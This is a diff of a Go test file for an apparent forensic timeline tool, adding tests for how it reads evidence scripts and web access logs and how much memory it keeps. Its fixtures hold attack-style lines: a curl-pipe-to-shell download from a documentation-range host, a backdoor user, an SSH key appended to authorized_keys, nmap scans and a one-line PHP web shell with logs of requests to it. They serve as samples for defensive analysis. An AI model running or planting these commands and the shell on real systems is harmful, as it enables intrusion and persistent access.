@@ -4,10 +4,11 @@ import (
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/hex"
+	"fmt"
 	"reflect"
+	"runtime"
 	"slices"
 	"strings"
-	"sync"
 	"testing"
 	"unicode/utf16"
 
@@ -21,6 +22,7 @@ import (
 	"github.com/get-sybers/slopmop/internal/structured"
 	"github.com/get-sybers/slopmop/internal/tactic"
 	"github.com/get-sybers/slopmop/internal/tooling"
+	"github.com/get-sybers/slopmop/internal/vars"
 )
 
 func loadTables(t *testing.T) Tables {
@@ -231,12 +233,11 @@ func TestBuildEmpty(t *testing.T) {
 	}
 }
 
-func TestSortByTime(t *testing.T) {
-	a := evidence.File{Path: "b.sh"}
-	b := evidence.File{Path: "a.sh"}
-	sorted := sortByTime([]evidence.File{a, b})
-	if sorted[0].Path != "a.sh" || sorted[1].Path != "b.sh" {
-		t.Errorf("sorted = %v %v, want a.sh b.sh", sorted[0].Path, sorted[1].Path)
+func TestAssembleOrdersByPathWhereNoTimeDoes(t *testing.T) {
+	files := []evidence.File{{Path: "b.sh"}, {Path: "a.sh"}}
+	steps := Build(files, nil, loadTables(t)).Steps
+	if steps[0].File.Path != "a.sh" || steps[1].File.Path != "b.sh" {
+		t.Errorf("steps = %v %v, want a.sh b.sh", steps[0].File.Path, steps[1].File.Path)
 	}
 }
 
@@ -689,41 +690,144 @@ func TestBuildNumbersLines(t *testing.T) {
 	}
 }
 
-// BuildWatched tells of each file as many times as Passes says, calls what
-// it is handed back each time, and builds what Build builds.
-func TestBuildWatchedTellsOfEveryPass(t *testing.T) {
-	res, err := inventory.ReadAll(evidencetest.Copy(t, "linux"), 0)
-	if err != nil {
+// Reading each file apart, in any order, and assembling the readings gives
+// what Build gives; the text of a file is asked for again only for a tie.
+func TestAssembleReadsEachFileApart(t *testing.T) {
+	tables := loadTables(t)
+	for _, name := range []string{"linux", "tooling", "weblog", "nemesiis"} {
+		t.Run(name, func(t *testing.T) {
+			res, err := inventory.ReadAll(evidencetest.Copy(t, name), 0)
+			if err != nil {
+				t.Fatal(err)
+			}
+			want := Build(res.Files, res.Texts, tables)
+			read := make([]Reading, len(res.Files))
+			for i, f := range res.Files {
+				read[len(read)-1-i] = Read(f, res.Texts[f.Path], tables)
+			}
+			asked := map[string]bool{}
+			got := Assemble(read, tables, func(path string) string {
+				asked[path] = true
+				return res.Texts[path]
+			})
+			if !reflect.DeepEqual(got, want) {
+				t.Error("the timeline differs from the one Build gives")
+			}
+			for _, s := range got.Steps {
+				if asked[s.File.Path] && s.Log == "" && s.Requests.Count == 0 {
+					t.Errorf("%s is no log and no request uses it, and its text was asked for again", s.File.Path)
+				}
+				if s.Log != "" && !asked[s.File.Path] {
+					t.Errorf("the requests of %s were tied without its text", s.File.Path)
+				}
+			}
+		})
+	}
+}
+
+// A reading keeps no part of the text it was read from: the texts of many
+// files are let go of while their readings are held.
+func TestReadingHoldsNoPartOfItsText(t *testing.T) {
+	tables := loadTables(t)
+	const files, size = 24, 2 << 20
+	text := func(i int) string {
+		var b strings.Builder
+		fmt.Fprintf(&b, "#!/bin/bash\nTARGET=10.20.%d.7\ncurl -s http://203.0.113.%d/stage.sh | sh\nuseradd -m svc%d\n", i, i, i)
+		fmt.Fprintf(&b, "echo \"$KEY\" >> ~/.ssh/authorized_keys\nnmap -sV 10.20.%d.0/24 > scan_%d.txt\n", i, i)
+		for n := 0; b.Len() < size; n++ {
+			fmt.Fprintf(&b, "# host-%d-%d.corp.example.com reached at 10.%d.%d.%d by user%d@example.com\n", i, n, i, n%250, n%199, n)
+		}
+		return b.String()
+	}
+	var before, after runtime.MemStats
+	runtime.GC()
+	runtime.ReadMemStats(&before)
+	held := make([]Reading, files)
+	for i := range held {
+		held[i] = Read(evidence.File{Path: fmt.Sprintf("run%d.sh", i), Role: evidence.Script}, text(i), tables)
+		if len(held[i].Step.Activities) == 0 || len(held[i].Step.Commands) == 0 || len(held[i].Step.Matches) == 0 {
+			t.Fatalf("run%d.sh shows nothing: the test reads no part of a text", i)
+		}
+		held[i].DropMatches()
+	}
+	runtime.GC()
+	runtime.ReadMemStats(&after)
+	// One text is 2 MiB: a reading that kept a part of its own would hold 48 MiB.
+	if grown := grownBy(before, after); grown > 8<<20 {
+		t.Errorf("%d readings hold %d MiB after their texts are let go of", files, grown>>20)
+	}
+	runtime.KeepAlive(held)
+}
+
+// Assemble ties the requests of each log to the files they use and lets go
+// of the log: what a file keeps of a request is no part of the text of a log.
+func TestAssembleHoldsNoLog(t *testing.T) {
+	tables := loadTables(t)
+	var err error
+	if tables.Fields, err = vars.LoadFields(); err != nil {
 		t.Fatal(err)
 	}
-	tables := loadTables(t)
-	var mu sync.Mutex
-	begun, done := map[string]int{}, 0
-	watched := BuildWatched(res.Files, res.Texts, tables, func(path string) func() {
-		mu.Lock()
-		defer mu.Unlock()
-		begun[path]++
-		return func() {
-			mu.Lock()
-			defer mu.Unlock()
-			done++
+	const logs, size = 12, 2 << 20
+	// Each log opens with two requests for the shell, earlier than the rest
+	// of any log, so the shell keeps requests of every log.
+	log := func(i int) string {
+		var b strings.Builder
+		for n := range 2 {
+			fmt.Fprintf(&b, "203.0.113.%d - - [08/Sep/2026:03:00:%02d +0000] \"GET /up/shell.php?c=id&run%d=1 HTTP/1.1\" 200 12 \"-\" \"curl/8.5.0\"\n", i+1, 2*i+n, i)
 		}
-	})
-	total := 0
-	for _, f := range res.Files {
-		want := 2
-		if f.Role == evidence.Script {
-			want = 3
+		for n := 0; b.Len() < size; n++ {
+			fmt.Fprintf(&b, "198.51.100.%d - - [08/Sep/2026:%02d:%02d:%02d +0000] \"GET /page/%d-%d.html HTTP/1.1\" 200 5123 \"-\" \"Mozilla/5.0\"\n",
+				n%250, 4+n/3600%20, n/60%60, n%60, i, n)
 		}
-		if begun[f.Path] != want {
-			t.Errorf("%s is told of %d times, want %d", f.Path, begun[f.Path], want)
+		return b.String()
+	}
+	shell := "<?php system($_GET['c']); echo $_GET['run0']; ?>\n"
+	read := []Reading{Read(evidence.File{Path: "up/shell.php", Role: evidence.Script}, shell, tables)}
+	for i := range logs {
+		read = append(read, Read(evidence.File{Path: fmt.Sprintf("access_%d.log", i), Role: evidence.Output}, log(i), tables))
+		read[i+1].DropMatches()
+	}
+	var before, after runtime.MemStats
+	runtime.GC()
+	runtime.ReadMemStats(&before)
+	steps := Assemble(read, tables, func(path string) string {
+		if path == "up/shell.php" {
+			return shell
 		}
-		total += want
+		var i int
+		if _, err := fmt.Sscanf(path, "access_%d.log", &i); err != nil {
+			t.Errorf("the text of %q was asked for", path)
+		}
+		return log(i)
+	}).Steps
+	runtime.GC()
+	runtime.ReadMemStats(&after)
+	var asked Requests
+	for _, s := range steps {
+		if s.File.Path == "up/shell.php" {
+			asked = s.Requests
+		}
 	}
-	if got := Passes(res.Files); got != total || done != total {
-		t.Errorf("Passes = %d and %d passes were done, want %d of each", got, done, total)
+	clients := map[string]bool{}
+	for _, a := range asked.Kept {
+		clients[a.Client] = true
 	}
-	if !reflect.DeepEqual(watched, Build(res.Files, res.Texts, tables)) {
-		t.Error("the timeline differs from the one Build gives")
+	if asked.Count != 2*logs || len(clients) != logs || !slices.Equal(asked.Kept[0].Variables, []string{"c", "run0"}) {
+		t.Fatalf("the shell is used by %d requests of %d clients, the first setting %q; want %d of %d, setting c and run0",
+			asked.Count, len(clients), asked.Kept[0].Variables, 2*logs, logs)
 	}
+	// One log is 2 MiB: requests that kept a part of their own would hold 24 MiB.
+	if grown := grownBy(before, after); grown > 8<<20 {
+		t.Errorf("the timeline holds %d MiB more once %d logs are tied and let go of", grown>>20, logs)
+	}
+	runtime.KeepAlive(steps)
+}
+
+// grownBy is how many bytes more the heap holds after than before, and 0
+// where it holds fewer.
+func grownBy(before, after runtime.MemStats) uint64 {
+	if after.HeapAlloc < before.HeapAlloc {
+		return 0
+	}
+	return after.HeapAlloc - before.HeapAlloc
 }
